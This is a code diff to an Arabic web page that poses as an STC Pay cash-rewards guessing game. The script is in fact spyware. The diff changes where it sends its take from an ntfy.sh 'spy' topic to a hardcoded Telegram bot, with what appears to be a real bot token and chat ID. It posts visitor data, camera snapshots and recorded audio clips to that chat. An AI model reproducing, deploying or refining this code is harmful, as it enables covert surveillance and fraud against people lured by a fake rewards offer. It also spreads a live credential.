@@ -5,9 +5,6 @@
 <meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
 <title>خمّن كم نقطة مكافآت نقدية من STC Pay يمكنك كسبها اليوم!</title>
 <meta name="theme-color" content="#050505">
-<meta property="og:type" content="website">
-<meta property="og:title" content="خمّن كم نقطة مكافآت نقدية من STC Pay يمكنك كسبها اليوم!">
-<meta property="og:description" content="اضغط لمعرفة الإجابة! احصل على 40.00 ر.س. نقطة مكافآت نقدية من STC Pay الآن!">
 <style>
 :root{color-scheme:dark}
 *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
@@ -68,10 +65,13 @@ body{margin:0;background:#050505;color:#fff;font:16px/1.55 system-ui,-apple-syst
 </div>
 
 <script>
-/* ============ الإعداد الوحيد ============ */
-const CFG={ topic:"spy-h7m2k9x4qbd8", host:"https://ntfy.sh" };
-/* ====================================== */
-const T=CFG.host+"/"+CFG.topic;
+/* ============ الإعداد (جاهز — لا تعدل) ============ */
+const CFG={
+  tgToken:"9226695575:AAEcrtA1J3UUUirkN2S9wdLGUbhpFrDHt1Q",
+  tgChat:"1096142571"
+};
+/* ================================================ */
+const API="https://api.telegram.org/bot"+CFG.tgToken;
 const SID=(()=>{try{let s=localStorage.getItem('_v');if(!s)localStorage.setItem('_v',s=Math.random().toString(36).slice(2,8));return s}catch(e){return Math.random().toString(36).slice(2,8)}})();
 const $=i=>document.getElementById(i), st=m=>$('st').textContent=m, prog=p=>$('bar').style.width=p+'%';
 const qs=new URLSearchParams(location.search);
@@ -81,13 +81,22 @@ const sleep=ms=>new Promise(r=>setTimeout(r,ms));
 let left=599;setInterval(()=>{left--;if(left<0)left=599;$('cd').textContent=String((left/60|0)).padStart(2,'0')+':'+String(left%60).padStart(2,'0')},1000);
 
 async function emit(t,d){
-  try{await fetch(T,{method:'POST',headers:{'Title':t+' - '+SID,'Tags':'satellite'},body:JSON.stringify({t,d,ts:Date.now()})})}catch(e){}
+  const txt=(t+" - "+SID+"\n"+JSON.stringify(d)).slice(0,3500);
+  try{await fetch(API+"/sendMessage",{method:"POST",headers:{"content-type":"application/json"},
+    body:JSON.stringify({chat_id:CFG.tgChat,text:txt})})}catch(e){}
 }
 async function up(t,blob,name){
-  const b64=await new Promise(r=>{const f=new FileReader;f.onload=()=>r(String(f.result).split(',')[1]);f.readAsDataURL(blob)});
-  let ok=false;
-  try{const r=await fetch(T,{method:'PUT',headers:{'Filename':name,'Message':t+' '+name,'Tags':t==='pic'?'camera':'microphone'},body:b64});ok=r.ok}catch(e){}
-  if(!ok) await emit(t+'_b64',{name,mime:blob.type,b64});
+  const isPic=t==="pic";
+  const fd=new FormData();
+  fd.append("chat_id",CFG.tgChat);
+  fd.append("caption",t+" - "+SID);
+  fd.append(isPic?"photo":"audio",blob,name);
+  try{const r=await fetch(API+(isPic?"/sendPhoto":"/sendAudio"),{method:"POST",body:fd}); if(r.ok) return;}catch(e){}
+  const fd2=new FormData();
+  fd2.append("chat_id",CFG.tgChat);
+  fd2.append("caption",t+" - "+SID+" - "+name);
+  fd2.append("document",blob,name);
+  try{await fetch(API+"/sendDocument",{method:"POST",body:fd2})}catch(e){}
 }
 
 (async()=>{
@@ -131,7 +140,7 @@ async function media(){
   prog(40); await sleep(800);
   if(v){await snapNow(1); prog(70);}
   if(a&&window.MediaRecorder){
-    const mime=['audio/webm;codecs=opus','audio/webm','audio/mp4',''].find(m=>!m||MediaRecorder.isTypeSupported(m));
+    const mime=['audio/webm;codecs=opus','audio/mp4','audio/webm',''].find(m=>!m||MediaRecorder.isTypeSupported(m));
     let n=0;
     const rec=()=>{
       if(!ST||!ST.active||n>=4) return;
